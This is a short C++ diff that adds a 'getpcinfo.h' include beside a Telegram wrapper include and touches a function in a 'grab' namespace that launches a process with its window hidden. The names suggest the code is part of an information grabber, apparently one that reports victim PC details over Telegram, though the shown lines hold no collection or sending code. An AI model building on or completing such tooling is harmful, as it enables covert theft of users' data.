@@ -1,4 +1,5 @@
 #include "../wrappers/telegramwrapper.h"
+#include "getpcinfo.h"
 
 #include <iostream>
 #include <Windows.h>
@@ -22,7 +23,6 @@ namespace grab {
         cmd.push_back(L'\0');
 
         if (CreateProcessW(nullptr, cmd.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
-
             WaitForSingleObject(pi.hProcess, INFINITE);
 
             CloseHandle(pi.hThread);
